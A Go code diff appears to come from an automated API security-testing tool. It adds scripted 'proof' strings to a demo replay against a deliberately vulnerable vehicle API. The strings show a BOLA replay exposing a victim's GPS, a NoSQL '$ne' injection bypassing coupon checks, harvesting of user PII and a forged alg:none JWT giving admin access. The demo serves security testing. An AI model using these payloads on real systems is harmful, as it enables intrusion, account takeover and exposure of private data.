@@ -94,8 +94,12 @@ func chainStarted(id, name string, steps ...[2]string) map[string]any {
 	}
 	return map[string]any{"id": id, "name": name, "steps": ss}
 }
-func chainStep(id, step string, ok bool) map[string]any {
-	return map[string]any{"chain_id": id, "step": step, "success": ok}
+func chainStep(id, step string, ok bool, proof ...string) map[string]any {
+	m := map[string]any{"chain_id": id, "step": step, "success": ok}
+	if len(proof) > 0 && proof[0] != "" {
+		m["proof"] = proof[0]
+	}
+	return m
 }
 func probeData(target string, ok bool) map[string]any {
 	return map[string]any{"target": target, "ok": ok}
@@ -173,7 +177,8 @@ func (r *demoReplayer) run() {
 	if !r.step(450, pipeline.EventChainStep, "exploit", "read own vehicle id", chainStep(c1, "read own vehicle id", true)) {
 		return
 	}
-	if !r.step(450, pipeline.EventChainStep, "exploit", "harvest foreign object id", chainStep(c1, "harvest foreign object id", true)) {
+	if !r.step(450, pipeline.EventChainStep, "exploit", "harvest foreign object id", chainStep(c1, "harvest foreign object id", true,
+		"GET /community/api/v2/community/posts/recent\nHTTP 200 OK\n{\"posts\":[{\"author\":{\"email\":\"robot001@example.com\",\n  \"vehicleid\":\"4bae9968-ec7f-4de3-a3a0-ba1b2ab5e5e5\"}}]}  ← foreign vehicle id harvested")) {
 		return
 	}
 	// Probe fan-out — replay harvested ids across the id-bearing endpoint.
@@ -181,7 +186,8 @@ func (r *demoReplayer) run() {
 	if r.aborted() {
 		return
 	}
-	if !r.step(500, pipeline.EventChainStep, "exploit", "replay foreign vehicle id", chainStep(c1, "replay foreign vehicle id", true)) {
+	if !r.step(500, pipeline.EventChainStep, "exploit", "replay foreign vehicle id", chainStep(c1, "replay foreign vehicle id", true,
+		"GET /identity/api/v2/vehicle/4bae9968-…/location  (attacker's own token)\nHTTP 200 OK\n{\"fullName\":\"Robot\",\"vehicleLocation\":{\"lat\":\"52.3765\",\"long\":\"4.9041\"}}  ← victim's LIVE GPS")) {
 		return
 	}
 	if !r.step(900, pipeline.EventFindingDiscovered, "exploit", "BOLA: another user's vehicle location",
@@ -207,7 +213,8 @@ func (r *demoReplayer) run() {
 	if !r.step(500, pipeline.EventChainStep, "exploit", "POST validate-coupon {\"$ne\":null}", chainStep(c2, "POST validate-coupon {\"$ne\":null}", true)) {
 		return
 	}
-	if !r.step(500, pipeline.EventChainStep, "exploit", "confirm coupon accepted", chainStep(c2, "confirm coupon accepted", true)) {
+	if !r.step(500, pipeline.EventChainStep, "exploit", "confirm coupon accepted", chainStep(c2, "confirm coupon accepted", true,
+		"POST /community/api/v2/coupon/validate-coupon\n{\"coupon_code\":{\"$ne\":null}}\nHTTP 200 OK  {\"coupon_code\":\"TRAC075\",\"amount\":\"75\"}  ← $ne bypassed validation")) {
 		return
 	}
 	if !r.step(400, pipeline.EventMilestone, "cost", "spent $0.31 so far (142310 in / 0 cached / 8120 out)", nil) {
@@ -231,7 +238,8 @@ func (r *demoReplayer) run() {
 	if !r.step(450, pipeline.EventChainStep, "exploit", "GET /community/api/v2/community/posts/recent", chainStep(c3, "GET /community/api/v2/community/posts/recent", true)) {
 		return
 	}
-	if !r.step(500, pipeline.EventChainStep, "exploit", "extract PII from response", chainStep(c3, "extract PII from response", true)) {
+	if !r.step(500, pipeline.EventChainStep, "exploit", "extract PII from response", chainStep(c3, "extract PII from response", true,
+		"8 users' PII exposed beyond the UI:\n  robot001@example.com · vehicleid 4bae9968-…\n  pogba006@example.com  · vehicleid 1c9b4f2a-…")) {
 		return
 	}
 	if !r.step(850, pipeline.EventFindingDiscovered, "exploit", "Excessive data exposure: community feed PII",
@@ -259,7 +267,8 @@ func (r *demoReplayer) run() {
 	if !r.step(400, pipeline.EventMilestone, "cost", "spent $0.66 so far (301884 in / 0 cached / 17740 out)", nil) {
 		return
 	}
-	if !r.step(600, pipeline.EventChainStep, "exploit", "access admin dashboard", chainStep(c4, "access admin dashboard", true)) {
+	if !r.step(600, pipeline.EventChainStep, "exploit", "access admin dashboard", chainStep(c4, "access admin dashboard", true,
+		"GET /identity/api/v2/admin  Authorization: Bearer <forged alg:none, role=admin>\nHTTP 200 OK  {\"role\":\"admin\",\"users\":[…]}  ← unsigned token accepted = account takeover")) {
 		return
 	}
 	if !r.step(1000, pipeline.EventFindingDiscovered, "exploit", "JWT alg:none accepted → account takeover",
